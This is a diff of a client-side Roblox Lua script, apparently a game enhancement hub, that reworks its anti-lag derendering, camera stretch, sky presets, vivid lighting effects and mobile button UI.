@@ -4367,7 +6059,7 @@ local function _alApplyLowPermanentSettings()
             terrain.WaterWaveSize = 0
             terrain.WaterWaveSpeed = 0
             terrain.WaterReflectance = 0
-            local clouds = skyTheme == "OFF" and terrain:FindFirstChildOfClass("Clouds")
+            local clouds = terrain:FindFirstChildOfClass("Clouds")
             if clouds then clouds.Enabled = false end
         end
     end)
@@ -4385,24 +6077,17 @@ local function _alChange(object, property, value)
 end
 
 local function _alIsProtectedVisual(object)
-    if object:GetAttribute("_ORSShiny") == true then return true end
-    if skyTheme ~= "OFF" and (object:IsA("Sky") or object:IsA("Atmosphere") or object:IsA("Clouds") or object:IsA("SunRaysEffect")) then
-        return true
-    end
-    local tagged = object
-    while tagged and tagged ~= Lighting do
-        if tagged:GetAttribute("_ORSSky") == true then return true end
-        tagged = tagged.Parent
-    end
     local char = LP.Character
     if char and (object == char or object:IsDescendantOf(char)) then return true end
+    if object:GetAttribute("_AdaptDuelsSky") == true then return true end
     local parent = object
     while parent and parent ~= workspace do
         if parent:IsA("LayerCollector") or parent:IsA("GuiObject") or parent:IsA("GuiBase2d") then
             return true
         end
         local name = parent.Name or ""
-        if name:match("^ORS") then
+        if name:match("^Crystal") or name:match("^Eclipse") or name:match("^ESP_")
+            or name:match("^BloodHounds") or name:match("^RivalHub") then
             return true
         end
         parent = parent.Parent
@@ -4437,6 +6122,7 @@ function applyAntiLagDerender(obj)
         elseif obj:IsA("SpecialMesh") then
             _alChange(obj, "TextureId", "")
         elseif obj:IsA("SurfaceAppearance") then
+            _alDetached[obj] = true
             _alChange(obj, "Parent", nil)
         elseif obj:IsA("Decal") or obj:IsA("Texture") then
             _alChange(obj, "Transparency", 1)
@@ -4475,7 +6161,7 @@ function applyAntiLagDerender(obj)
                     _alAnimators[obj] = true
                     local token = _alGeneration
                     local ok, conn = pcall(function()
-                        return hubConnect(obj.AnimationPlayed, function(track)
+                        return obj.AnimationPlayed:Connect(function(track)
                             if not _alRunning or _alGeneration ~= token then return end
                             task.defer(function()
                                 if _alRunning and _alGeneration == token then
@@ -4524,14 +6210,14 @@ function enableAntiLag()
 
     pcall(function() game:GetService("ReplicatedFirst"):RemoveDefaultLoadingScreen() end)
 
-    table.insert(_alConns, hubConnect(workspace.DescendantAdded, function(obj)
+    table.insert(_alConns, workspace.DescendantAdded:Connect(function(obj)
         task.defer(function()
             if _alRunning and _alGeneration == token then
                 pcall(applyAntiLagDerender, obj)
             end
         end)
     end))
-    table.insert(_alConns, hubConnect(Lighting.DescendantAdded, function(obj)
+    table.insert(_alConns, Lighting.DescendantAdded:Connect(function(obj)
         task.defer(function()
             if _alRunning and _alGeneration == token then
                 pcall(applyAntiLagDerender, obj)
@@ -4540,7 +6226,7 @@ function enableAntiLag()
     end))
 
     local function walkBatched(roots, apply, shouldContinue)
-        hubSpawn(function()
+        task.spawn(function()
             local pending = {}
             for _, root in ipairs(roots) do
                 if root then
@@ -4575,6 +6261,8 @@ function disableAntiLag()
     antiLagEnabled = false
     _alGeneration = _alGeneration + 1
 
+    if _alScanCancel then pcall(_alScanCancel); _alScanCancel = nil end
+
     for _, conn in ipairs(_alConns) do pcall(function() conn:Disconnect() end) end
     _alConns = {}
 
@@ -4584,6 +6272,7 @@ function disableAntiLag()
         end
     end
     _alSaved = setmetatable({}, { __mode = "k" })
+    _alDetached = {}
     _alAnimators = setmetatable({}, { __mode = "k" })
 
     for track, state in pairs(_alStoppedTracks) do
@@ -4610,51 +6299,94 @@ function disableAntiLag()
         end)
         _alLightOrig = nil
     end
-    if potatoGraphicsEnabled then task.defer(enablePotatoGraphics) end
-    if skyTheme ~= "OFF" then pcall(applyCustomSky, skyTheme) end
 end
 
-function enableFov()
-    fovEnabled = true
+function applyStretchFOV(val)
     local cam = workspace.CurrentCamera
-    if cam and origFOV == nil then origFOV = cam.FieldOfView or 70 end
-    if cam then cam.FieldOfView = FOV_VALUE end
-    if fovConn then return end
-    fovConn = hubConnect(RunService.RenderStepped, function()
-        if not fovEnabled then
-            if fovConn then fovConn:Disconnect(); fovConn = nil end
+    if cam then pcall(function() cam.FieldOfView = val end) end
+end
+
+function enableStretch()
+    if stretchConn then return end
+    stretchEnabled = true
+    local cam = workspace.CurrentCamera
+    if not cam then return end
+    origFOV = cam.FieldOfView or 70
+    applyStretchFOV(stretchFOV)
+    stretchConn = RunService.RenderStepped:Connect(function()
+        if not stretchEnabled then
+            stretchConn:Disconnect()
+            stretchConn = nil
             return
         end
-        local currentCamera = workspace.CurrentCamera
-        if currentCamera then
-            if origFOV == nil then origFOV = currentCamera.FieldOfView or 70 end
-            if currentCamera.FieldOfView ~= FOV_VALUE then currentCamera.FieldOfView = FOV_VALUE end
-        end
+        local c = workspace.CurrentCamera
+        if c then c.CFrame = c.CFrame * _CFnew(0,0,0,1,0,0,0,0.7,0,0,0,1) end
+    end)
+    if stretchFovConn then stretchFovConn:Disconnect() end
+    stretchFovConn = RunService.RenderStepped:Connect(function()
+        if stretchEnabled then applyStretchFOV(stretchFOV)
+        else stretchFovConn:Disconnect(); stretchFovConn = nil end
     end)
 end
 
-function disableFov()
-    fovEnabled = false
-    if fovConn then fovConn:Disconnect(); fovConn = nil end
+function disableStretch()
+    stretchEnabled = false
+    if stretchConn then stretchConn:Disconnect(); stretchConn = nil end
+    if stretchFovConn then stretchFovConn:Disconnect(); stretchFovConn = nil end
     local cam = workspace.CurrentCamera
-    if cam then cam.FieldOfView = origFOV or 70 end
-    origFOV = nil
+    if cam then pcall(function() cam.FieldOfView = origFOV or 70 end) end
 end
 
-SKY_PRESETS_LIST = {"OFF","Crimson","Neon City","Amethyst","Golden Hour","Frost Moon","Rose Gold","Abyss","Matrix","Candy","Retro Sun","Night","Aurora","Sunset","Galaxy","Cyber","Sakura","Pink Night","Blood Moon","Emerald Dawn","Volcanic","Arctic","Midnight Ocean","Vaporwave","Toxic","Solar Eclipse","Hellscape","Heaven","Storm","Sunrise","Deep Space","Lavender Dream","Inferno","Mint Sky"}
+local function saveLightingState()
+    if _originalLighting then return end
+    _originalLighting = {
+        Brightness = Lighting.Brightness, ClockTime = Lighting.ClockTime,
+        OutdoorAmbient = Lighting.OutdoorAmbient, GlobalShadows = Lighting.GlobalShadows,
+        FogEnd = Lighting.FogEnd, FogStart = Lighting.FogStart,
+        FogColor = Lighting.FogColor, Ambient = Lighting.Ambient,
+        ColorCorrection = nil, Bloom = nil,
+    }
+    for _, e in ipairs(Lighting:GetChildren()) do
+        if e:IsA("ColorCorrectionEffect") then
+            _originalLighting.ColorCorrection = { Enabled = e.Enabled, Brightness = e.Brightness, Contrast = e.Contrast, Saturation = e.Saturation, TintColor = e.TintColor }
+        elseif e:IsA("BloomEffect") then
+            _originalLighting.Bloom = { Enabled = e.Enabled, Intensity = e.Intensity, Size = e.Size, Threshold = e.Threshold }
+        end
+    end
+end
+
+local function restoreLightingState()
+    if not _originalLighting then return end
+    local old = _originalLighting
+    Lighting.Brightness = old.Brightness
+    Lighting.ClockTime = old.ClockTime
+    Lighting.OutdoorAmbient = old.OutdoorAmbient
+    Lighting.GlobalShadows = old.GlobalShadows
+    Lighting.FogEnd = old.FogEnd
+    Lighting.FogStart = old.FogStart
+    Lighting.FogColor = old.FogColor
+    Lighting.Ambient = old.Ambient
+    if old.ColorCorrection then
+        local cc = Lighting:FindFirstChildOfClass("ColorCorrectionEffect")
+        if cc then
+            cc.Enabled = old.ColorCorrection.Enabled; cc.Brightness = old.ColorCorrection.Brightness
+            cc.Contrast = old.ColorCorrection.Contrast; cc.Saturation = old.ColorCorrection.Saturation
+            cc.TintColor = old.ColorCorrection.TintColor
+        end
+    end
+    if old.Bloom then
+        local bloom = Lighting:FindFirstChildOfClass("BloomEffect")
+        if bloom then
+            bloom.Enabled = old.Bloom.Enabled; bloom.Intensity = old.Bloom.Intensity
+            bloom.Size = old.Bloom.Size; bloom.Threshold = old.Bloom.Threshold
+        end
+    end
+end
+
+SKY_PRESETS_LIST = {"Off","Night","Aurora","Sunset","Galaxy","Cyber","Sakura","Pink Night","Blood Moon","Emerald Dawn","Volcanic","Arctic","Midnight Ocean","Vaporwave","Toxic","Solar Eclipse","Hellscape","Heaven","Storm","Sunrise","Deep Space","Lavender Dream","Inferno","Mint Sky"}
 
 SKY_PRESETS = {
-    ["OFF"]={kind="off"},
-    ["Crimson"]={clock=21,brightness=1.8,ambient={105,25,35},outAmb={125,35,45},sky={stars=2600,moon=20,sun=0,moonTex=true},atm={dens=0.55,color={190,40,55},decay={95,12,24},glare=0.8,haze=2.0},clouds={cover=0.45,dens=0.5,color={110,28,38}}},
-    ["Neon City"]={clock=21.5,brightness=2.5,ambient={35,65,115},outAmb={45,80,135},sky={stars=1800,moon=12},atm={dens=0.42,color={70,130,255},decay={210,30,210},glare=2.4,haze=2.2},clouds={cover=0.4,dens=0.55,color={120,90,200}}},
-    ["Amethyst"]={clock=19.5,brightness=2.3,ambient={95,65,145},outAmb={120,85,170},sky={stars=3200,moon=18,sun=0,moonTex=true},atm={dens=0.48,color={170,100,255},decay={75,40,150},glare=1.1,haze=1.7}},
-    ["Golden Hour"]={clock=17.2,brightness=3.0,ambient={185,135,75},outAmb={205,150,85},sky={stars=0,sun=22,moon=0},atm={dens=0.4,color={255,190,95},decay={255,120,45},glare=2.2,haze=1.8},clouds={cover=0.5,dens=0.45,color={255,210,145}}},
-    ["Frost Moon"]={clock=0.5,brightness=1.8,ambient={80,105,145},outAmb={95,120,165},sky={stars=6500,moon=28,sun=0,moonTex=true},atm={dens=0.45,color={125,185,255},decay={45,80,145},glare=0.6,haze=1.4},clouds={cover=0.35,dens=0.4,color={180,220,255}}},
-    ["Rose Gold"]={clock=18,brightness=2.6,ambient={170,95,115},outAmb={195,120,140},sky={stars=300,sun=17,moon=0},atm={dens=0.42,color={255,170,185},decay={175,70,95},glare=1.7,haze=1.9},clouds={cover=0.55,dens=0.5,color={255,205,195}}},
-    ["Abyss"]={clock=1,brightness=1.1,ambient={25,35,75},outAmb={30,45,90},sky={stars=9000,moon=16,sun=0,moonTex=true},atm={dens=0.28,color={30,60,150},decay={5,10,45},glare=0.2,haze=0.4}},
-    ["Matrix"]={clock=2,brightness=1.7,ambient={35,100,50},outAmb={45,115,60},sky={stars=2400,moon=10,sun=0},atm={dens=0.5,color={70,210,95},decay={20,95,35},glare=1.7,haze=2.1},clouds={cover=0.55,dens=0.7,color={35,125,65}}},
-    ["Candy"]={clock=14,brightness=3.4,ambient={180,135,195},outAmb={205,155,215},sky={stars=1200,moon=0,sun=12},atm={dens=0.35,color={255,170,220},decay={125,210,255},glare=1.8,haze=1.5},clouds={cover=0.6,dens=0.45,color={250,220,255}}},
-    ["Retro Sun"]={clock=16.5,brightness=2.6,ambient={180,95,155},outAmb={205,110,170},sky={stars=0,sun=24,moon=0},atm={dens=0.46,color={255,150,95},decay={125,45,180},glare=2.5,haze=2.4},clouds={cover=0.4,dens=0.5,color={255,185,125}}},
+    ["Off"]={kind="off"},
     ["Night"]={clock=22,brightness=2,ambient={110,100,130},outAmb={120,110,140},sky={stars=4000,moon=18,sun=0,moonTex=true},atm={dens=0.45,color={120,60,180},decay={60,20,100},glare=0.5,haze=1.2}},
     ["Aurora"]={clock=14,brightness=3,ambient={150,120,150},outAmb={160,130,150},atm={dens=0.55,color={255,80,200},decay={255,20,150},glare=2.5,haze=3},clouds={cover=0.7,dens=0.7,color={255,240,250}}},
     ["Sunset"]={clock=17.2,brightness=2.5,ambient={170,120,100},outAmb={180,130,110},sky={stars=0,sun=25,moon=0},atm={dens=0.5,color={255,130,60},decay={255,80,30},glare=2,haze=2.5},clouds={cover=0.55,dens=0.55,color={255,200,140}}},
@@ -4684,47 +6416,50 @@ local function _vC3(t) return Color3.fromRGB(t[1], t[2], t[3]) end
 
 function _v4mpClearSky()
     for _, child in ipairs(Lighting:GetChildren()) do
-        if child:GetAttribute("_ORSSky") then
-            child:Destroy()
+        if child:GetAttribute("_AdaptDuelsSky") then
+            pcall(function() child:Destroy() end)
         end
     end
     local terrain = workspace:FindFirstChildOfClass("Terrain")
     if terrain then
         for _, child in ipairs(terrain:GetChildren()) do
-            if child:GetAttribute("_ORSSky") then
-                child:Destroy()
+            if child:GetAttribute("_AdaptDuelsSky") then
+                pcall(function() child:Destroy() end)
             end
         end
     end
 end
 
 function applyCustomSky(mode)
-    local preset = SKY_PRESETS[mode]
-    if not preset then return false end
     _v4mpClearSky()
-    if preset.kind == "off" then
+    local preset = SKY_PRESETS[mode]
+    if not preset or preset.kind == "off" then
         Lighting.ClockTime = 14
         Lighting.Brightness = 2
-        Lighting.OutdoorAmbient = Color3.fromRGB(35, 8, 12)
-        Lighting.Ambient = Color3.fromRGB(35, 8, 12)
+        Lighting.OutdoorAmbient = Color3.fromRGB(127,127,127)
+        Lighting.Ambient = Color3.fromRGB(127,127,127)
         Lighting.FogEnd = 100000
         Lighting.GlobalShadows = true
-        skyTheme = "OFF"
-        return true
+        skyTheme = "Off"
+        return
     end
     Lighting.FogStart = 0
     Lighting.FogEnd = 100000
-    Lighting.FogColor = Color3.fromRGB(45, 45, 45)
+    Lighting.FogColor = Color3.fromRGB(200,200,200)
     Lighting.ColorShift_Top = Color3.fromRGB(0,0,0)
     Lighting.ColorShift_Bottom = Color3.fromRGB(0,0,0)
     Lighting.GlobalShadows = true
     Lighting.ClockTime = preset.clock or 14
-    Lighting.Brightness = preset.brightness or 2
+    Lighting.Brightness = math.max(tonumber(preset.brightness) or 2, 2.5)
     if preset.outAmb then Lighting.OutdoorAmbient = _vC3(preset.outAmb) end
     if preset.ambient then Lighting.Ambient = _vC3(preset.ambient) end
+    local amb = Lighting.Ambient
+    local out = Lighting.OutdoorAmbient
+    Lighting.Ambient = Color3.fromRGB(math.max(amb.R * 255, 135), math.max(amb.G * 255, 135), math.max(amb.B * 255, 135))
+    Lighting.OutdoorAmbient = Color3.fromRGB(math.max(out.R * 255, 145), math.max(out.G * 255, 145), math.max(out.B * 255, 145))
     if preset.sky then
         local skyInst = Instance.new("Sky")
-        skyInst:SetAttribute("_ORSSky", true)
+        skyInst:SetAttribute("_AdaptDuelsSky", true)
         if preset.sky.stars then skyInst.StarCount = preset.sky.stars end
         if preset.sky.moon then skyInst.MoonAngularSize = preset.sky.moon end
         if preset.sky.sun then skyInst.SunAngularSize = preset.sky.sun end
@@ -4733,7 +6468,7 @@ function applyCustomSky(mode)
     end
     if preset.atm then
         local atm = Instance.new("Atmosphere")
-        atm:SetAttribute("_ORSSky", true)
+        atm:SetAttribute("_AdaptDuelsSky", true)
         atm.Density = preset.atm.dens or 0.3
         atm.Color = _vC3(preset.atm.color)
         atm.Decay = _vC3(preset.atm.decay)
@@ -4744,116 +6479,100 @@ function applyCustomSky(mode)
     local terrain = workspace:FindFirstChildOfClass("Terrain")
     if preset.clouds and terrain then
         local clouds = Instance.new("Clouds")
-        clouds:SetAttribute("_ORSSky", true)
+        clouds:SetAttribute("_AdaptDuelsSky", true)
         clouds.Cover = preset.clouds.cover or 0.5
         clouds.Density = preset.clouds.dens or 0.5
         clouds.Color = _vC3(preset.clouds.color)
         clouds.Parent = terrain
     end
     skyTheme = mode
-    return true
 end
 
-local shinyModeEnabled = false
-local function getORSShinyState()
-    local state = rawget(_G, "__ORSShiny")
-    if type(state) ~= "table" then
-        state = {shinyEnabled = false, runtimeOn = false, shinyConns = {}, shinyOriginals = {}}
-        _G.__ORSShiny = state
+function enableVividGraphics()
+    if vividGraphicsEnabled and #_vividEffects > 0 then return end
+    vividGraphicsEnabled = true
+    for _, eff in ipairs(_vividEffects) do
+        pcall(function() eff:Destroy() end)
     end
-    if type(state.shinyConns) ~= "table" then state.shinyConns = {} end
-    if type(state.shinyOriginals) ~= "table" then state.shinyOriginals = {} end
-    return state
-end
-local _orsShinyState = getORSShinyState()
-for _, conn in ipairs(_orsShinyState.shinyConns) do pcall(function() conn:Disconnect() end) end
-for obj, saved in pairs(_orsShinyState.shinyOriginals) do
-    pcall(function()
-        obj.Material = saved.Material
-        obj.Reflectance = saved.Reflectance
-        obj.CastShadow = saved.CastShadow
+    _vividEffects = {}
+    local color = Instance.new("ColorCorrectionEffect")
+    color.Parent = Lighting
+    color.Saturation = 0.6; color.Contrast = 0.4; color.Brightness = 0.05
+    color.TintColor = Color3.fromRGB(255, 240, 220)
+    table.insert(_vividEffects, color)
+    local bloom = Instance.new("BloomEffect")
+    bloom.Parent = Lighting
+    bloom.Intensity = 0.8; bloom.Size = 24; bloom.Threshold = 1
+    table.insert(_vividEffects, bloom)
+    local atmosphere = Instance.new("Atmosphere")
+    atmosphere.Parent = Lighting
+    atmosphere.Density = 0.3; atmosphere.Offset = 0.25
+    atmosphere.Color = Color3.fromRGB(199, 199, 255)
+    atmosphere.Decay = Color3.fromRGB(106, 112, 125)
+    atmosphere.Glare = 0.2; atmosphere.Haze = 1
+    table.insert(_vividEffects, atmosphere)
+    local sun = Instance.new("SunRaysEffect")
+    sun.Parent = Lighting
+    sun.Intensity = 0.2; sun.Spread = 0.8
+    table.insert(_vividEffects, sun)
+    local dof = Instance.new("DepthOfFieldEffect")
+    dof.Parent = Lighting
+    dof.FocusDistance = 25; dof.InFocusRadius = 10
+    dof.NearIntensity = 0.2; dof.FarIntensity = 0.4
+    table.insert(_vividEffects, dof)
+    task.spawn(function()
+        while vividGraphicsEnabled and color and color.Parent do
+            color.Contrast = 0.35 + math.sin(tick() * 2) * 0.05
+            task.wait(0.03)
+        end
     end)
 end
-_orsShinyState.shinyConns = {}
-_orsShinyState.shinyOriginals = {}
-_orsShinyState.shinyEnabled = false
-_orsShinyState.runtimeOn = false
-for _, effectName in ipairs({"ORSShinyBloom", "ORSShinySunRays", "ORSShinyColorCorrection"}) do
-    local effect = Lighting:FindFirstChild(effectName)
-    if effect then pcall(function() effect:Destroy() end) end
-end
-local function orsShinyEffect(className, name)
-    local inst = Lighting:FindFirstChild(name)
-    if inst and not inst:IsA(className) then pcall(function() inst:Destroy() end); inst = nil end
-    if not inst then
-        inst = Instance.new(className)
-        inst.Name = name
-        inst.Parent = Lighting
+
+function disableVividGraphics()
+    vividGraphicsEnabled = false
+    for _, eff in ipairs(_vividEffects) do
+        pcall(function() eff:Destroy() end)
     end
-    return inst
+    _vividEffects = {}
 end
-local function applyORSShinyEffects()
-    local bloom = orsShinyEffect("BloomEffect", "ORSShinyBloom")
-    bloom.Intensity, bloom.Size, bloom.Threshold, bloom.Enabled = 1.6, 52, 0.75, true
-    local rays = orsShinyEffect("SunRaysEffect", "ORSShinySunRays")
-    rays.Intensity, rays.Spread, rays.Enabled = 0.55, 1, true
-    local correction = orsShinyEffect("ColorCorrectionEffect", "ORSShinyColorCorrection")
-    correction.Saturation, correction.Contrast, correction.Brightness, correction.Enabled = 0.9, 0.22, 0.07, true
-end
-local function startORSShiny()
-    local state = _orsShinyState
-    shinyModeEnabled = true
-    state.shinyEnabled = true
-    if state.runtimeOn then pcall(applyORSShinyEffects); return end
-    state.runtimeOn = true
-    local function shinePart(obj)
-        pcall(function()
-            if not obj:IsA("BasePart") then return end
-            state.shinyOriginals[obj] = state.shinyOriginals[obj]
-                or {Material = obj.Material, Reflectance = obj.Reflectance, CastShadow = obj.CastShadow}
-            obj.Material = Enum.Material.SmoothPlastic
-            obj.Reflectance = 0.75
-            obj.CastShadow = false
-            obj:SetAttribute("_ORSShiny", true)
-        end)
-    end
-    for _, obj in ipairs(workspace:GetDescendants()) do shinePart(obj) end
-    for _, conn in ipairs(state.shinyConns) do pcall(function() conn:Disconnect() end) end
-    state.shinyConns = {}
-    table.insert(state.shinyConns, hubConnect(workspace.DescendantAdded, function(obj)
-        if state.shinyEnabled then shinePart(obj) end
-    end))
-    pcall(applyORSShinyEffects)
-end
-local function stopORSShiny()
-    local state = _orsShinyState
-    shinyModeEnabled = false
-    state.shinyEnabled = false
-    state.runtimeOn = false
-    for _, conn in ipairs(state.shinyConns) do pcall(function() conn:Disconnect() end) end
-    state.shinyConns = {}
-    for obj, saved in pairs(state.shinyOriginals) do
-        pcall(function()
-            obj.Material = saved.Material
-            obj.Reflectance = saved.Reflectance
-            obj.CastShadow = saved.CastShadow
-            obj:SetAttribute("_ORSShiny", nil)
-        end)
-    end
-    state.shinyOriginals = {}
-    for _, name in ipairs({"ORSShinyBloom", "ORSShinySunRays", "ORSShinyColorCorrection"}) do
-        local inst = Lighting:FindFirstChild(name)
-        if inst then pcall(function() inst:Destroy() end) end
-    end
+
+function toggleVividGraphics(on)
+    if on then enableVividGraphics() else disableVividGraphics() end
+    saveAllSettings(true)
 end
 
 function applyHideButtons(state)
-    hideButtonsEnabled = state == true
-
-    if MobilePanel then
-        MobilePanel.Enabled = orsMobileButtonsEnabled and not hideButtonsEnabled
-        for _, child in ipairs(MobilePanel:GetChildren()) do
-            if child:IsA("GuiObject") then child.Visible = not hideButtonsEnabled end
+    hideButtonsEnabled = state
+    if not MobilePanel then return end
+    for _, child in ipairs(MobilePanel:GetChildren()) do
+        if child:IsA("TextButton") then
+            local sc = child:FindFirstChildOfClass("UIScale")
+            if state then
+                -- hide with shrink + fade
+                if sc then
+                    TS:Create(sc, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {Scale = 0.4}):Play()
+                end
+                TS:Create(child, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {BackgroundTransparency = 0.9, TextTransparency = 1}):Play()
+                task.delay(0.23, function()
+                    if child and child.Parent and hideButtonsEnabled then
+                        child.Visible = false
+                        child.BackgroundTransparency = 0
+                        child.TextTransparency = 0
+                        if sc then sc.Scale = floatingButtonScale or 1 end
+                    end
+                end)
+            else
+                child.Visible = true
+                child.BackgroundTransparency = 0.5
+                if sc then sc.Scale = 0.4 end
+                if sc then
+                    TS:Create(sc, TweenInfo.new(0.28, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Scale = floatingButtonScale or 1}):Play()
+                end
+                TS:Create(child, TweenInfo.new(0.25, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
+                task.defer(function()
+                    pcall(function() paintFloatingBtn(child, child:GetAttribute("MobActive") == true) end)
+                end)
+            end
         end
     end
 end
@@ -4864,70 +6583,256 @@ function toggleHideButtons(on)
     saveAllSettings(true)
 end
 
-function paintFloatingBtn(btnFrame, active)
-    if not btnFrame then return end
-    local bg = btnFrame:FindFirstChild("BtnGrad")
-    local label = btnFrame:FindFirstChild("TextLabel")
-    local stroke = btnFrame:FindFirstChildOfClass("UIStroke")
-    local glow = btnFrame:FindFirstChild("ActiveGlow")
-    local info = TweenInfo.new(0.18, Enum.EasingStyle.Quint, Enum.EasingDirection.Out)
-    if active then
-        btnFrame.BackgroundColor3 = Color3.fromRGB(45, 45, 45)
-        if bg then
-            bg.Color = ColorSequence.new({
-                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(90, 90, 90)),
-                ColorSequenceKeypoint.new(0.50, Color3.fromRGB(50, 50, 50)),
-                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(30, 30, 30)),
-            })
-        end
-        if label then TS:Create(label, info, {TextColor3 = Color3.fromRGB(255, 255, 255)}):Play() end
-        if stroke then
-            TS:Create(stroke, info, {Color = Color3.fromRGB(220, 220, 220), Thickness = 1.8, Transparency = 0.05}):Play()
-        end
-        if glow then
-            glow.BackgroundColor3 = Color3.fromRGB(220, 220, 220)
-            glow.Visible = true
-            TS:Create(glow, info, {BackgroundTransparency = 0.35}):Play()
-        end
-    else
-        btnFrame.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
-        if bg then
-            bg.Color = ColorSequence.new({
-                ColorSequenceKeypoint.new(0.00, Color3.fromRGB(35, 35, 35)),
-                ColorSequenceKeypoint.new(0.55, Color3.fromRGB(18, 18, 18)),
-                ColorSequenceKeypoint.new(1.00, Color3.fromRGB(8, 8, 8)),
-            })
-        end
-        if label then TS:Create(label, info, {TextColor3 = Color3.fromRGB(235, 235, 235)}):Play() end
-        if stroke then
-            TS:Create(stroke, info, {Color = Color3.fromRGB(90, 90, 90), Thickness = 1.2, Transparency = 0.25}):Play()
-        end
-        if glow then TS:Create(glow, info, {BackgroundTransparency = 1}):Play() end
+function MVPUI.new(class, parent, props)
+    local object = Instance.new(class)
+    for key, value in pairs(props or {}) do object[key] = value end
+    object.Parent = parent
+    return object
+end
+function MVPUI.round(object, radius)
+    local corner = object:FindFirstChildOfClass("UICorner") or Instance.new("UICorner", object)
+    corner.CornerRadius = UDim.new(0, radius or 12)
+    return corner
+end
+function MVPUI.stroke(object, color, transparency, thickness)
+    return MVPUI.new("UIStroke", object, {Color = color, Transparency = transparency or 0,
+        Thickness = thickness or 1, ApplyStrokeMode = Enum.ApplyStrokeMode.Border})
+end
+function MVPUI.text(parent, text, position, size, fontSize, color, z)
+    return MVPUI.new("TextLabel", parent, {Text = text, Position = position, Size = size,
+        BackgroundTransparency = 1, TextColor3 = color or Color3.fromRGB(235, 245, 255),
+        Font = Enum.Font.GothamBold, TextSize = fontSize or 12, ZIndex = z or 8,
+        TextXAlignment = Enum.TextXAlignment.Left, TextTruncate = Enum.TextTruncate.AtEnd})
+end
+function MVPUI.pumpkin(parent, position, size, z)
+    local root = MVPUI.new("Frame", parent, {Name = "Pumpkin", Size = UDim2.fromOffset(size, size),
+        Position = position, BackgroundTransparency = 1, ZIndex = z, Active = false})
+    local function part(x, y, w, h, color, radius, rotation)
+        local object = MVPUI.new("Frame", root, {Size = UDim2.fromScale(w, h), Position = UDim2.fromScale(x, y),
+            BackgroundColor3 = color, BorderSizePixel = 0, Rotation = rotation or 0, ZIndex = z + 1})
+        MVPUI.round(object, radius)
+        return object
     end
+    part(0.42, 0.02, 0.12, 0.23, Color3.fromRGB(112, 125, 65), 3, 16)
+    part(0.04, 0.22, 0.92, 0.68, Color3.fromRGB(164, 64, 24), size)
+    part(0.09, 0.20, 0.52, 0.70, Color3.fromRGB(246, 115, 37), size)
+    part(0.40, 0.20, 0.51, 0.70, Color3.fromRGB(222, 88, 27), size)
+    local lobe = part(0.29, 0.17, 0.43, 0.75, Color3.fromRGB(255, 156, 63), size)
+    MVPUI.new("UIGradient", lobe, {Rotation = 90, Color = ColorSequence.new(
+        Color3.fromRGB(255, 212, 130), Color3.fromRGB(218, 96, 32))})
+    part(0.24, 0.38, 0.16, 0.12, Color3.fromRGB(33, 20, 17), 2, -20)
+    part(0.61, 0.38, 0.16, 0.12, Color3.fromRGB(33, 20, 17), 2, 20)
+    part(0.33, 0.65, 0.35, 0.10, Color3.fromRGB(44, 24, 17), 3)
+    part(0.43, 0.62, 0.06, 0.08, Color3.fromRGB(255, 173, 80), 1)
+    part(0.55, 0.68, 0.06, 0.08, Color3.fromRGB(255, 173, 80), 1)
+    return root
+end
+function MVPUI.web(parent, position, size, z)
+    local root = MVPUI.new("Frame", parent, {Name = "Web", Position = position,
+        Size = UDim2.fromOffset(size, size), BackgroundTransparency = 1, ZIndex = z})
+    local function line(x1, y1, x2, y2)
+        local dx, dy = x2 - x1, y2 - y1
+        MVPUI.new("Frame", root, {Size = UDim2.fromOffset(math.sqrt(dx * dx + dy * dy), 1),
+            Position = UDim2.fromOffset((x1 + x2) / 2, (y1 + y2) / 2), AnchorPoint = Vector2.new(0.5, 0.5),
+            Rotation = math.deg(math.atan2(dy, dx)), BackgroundColor3 = Color3.fromRGB(220, 174, 128),
+            BackgroundTransparency = 0.84, BorderSizePixel = 0, ZIndex = z})
+    end
+    for i = 0, 4 do
+        local a = math.pi * i / 8
+        line(0, 0, math.cos(a) * size, math.sin(a) * size)
+    end
+    for ring = 1, 3 do
+        local r = size * ring / 3
+        for i = 0, 3 do
+            local a, b = math.pi * i / 8, math.pi * (i + 1) / 8
+            line(math.cos(a) * r, math.sin(a) * r, math.cos(b) * r, math.sin(b) * r)
+        end
+    end
+    return root
+end
+function MVPUI.sectionIcon(parent, name, position, size, color, z)
+    local root = MVPUI.new("Frame", parent, {Name = "SectionIcon", Position = position,
+        Size = UDim2.fromOffset(size, size), BackgroundTransparency = 1, ZIndex = z})
+    local function line(x1, y1, x2, y2, thickness)
+        local dx, dy = x2 - x1, y2 - y1
+        local ink = MVPUI.new("Frame", root, {Name = "IconInk", AnchorPoint = Vector2.new(0.5, 0.5),
+            Position = UDim2.fromScale((x1 + x2) / 2, (y1 + y2) / 2),
+            Size = UDim2.fromOffset(math.sqrt(dx * dx + dy * dy) * size, thickness or 1.6),
+            BackgroundColor3 = color, BorderSizePixel = 0, Rotation = math.deg(math.atan2(dy, dx)), ZIndex = z})
+        MVPUI.round(ink, 2)
+    end
+    local function box(x, y, w, h, radius, solid)
+        local object = MVPUI.new("Frame", root, {Name = "IconInk", Position = UDim2.fromScale(x, y),
+            Size = UDim2.fromScale(w, h), BackgroundColor3 = color, BackgroundTransparency = solid and 0 or 1,
+            BorderSizePixel = 0, ZIndex = z})
+        MVPUI.round(object, radius)
+        if not solid then MVPUI.stroke(object, color, 0, 1.4) end
+        return object
+    end
+    if name == "Speed" then
+        line(0.18, 0.22, 0.44, 0.5); line(0.44, 0.5, 0.18, 0.78)
+        line(0.52, 0.22, 0.79, 0.5); line(0.79, 0.5, 0.52, 0.78)
+    elseif name == "Custom" then
+        line(0.5, 0.1, 0.83, 0.24); line(0.83, 0.24, 0.78, 0.62)
+        line(0.78, 0.62, 0.5, 0.88); line(0.5, 0.88, 0.22, 0.62)
+        line(0.22, 0.62, 0.17, 0.24); line(0.17, 0.24, 0.5, 0.1)
+        line(0.36, 0.47, 0.47, 0.58); line(0.47, 0.58, 0.66, 0.37)
+    elseif name == "Visual" then
+        box(0.15, 0.15, 0.27, 0.27, 2, false)
+        box(0.58, 0.15, 0.27, 0.27, 2, true)
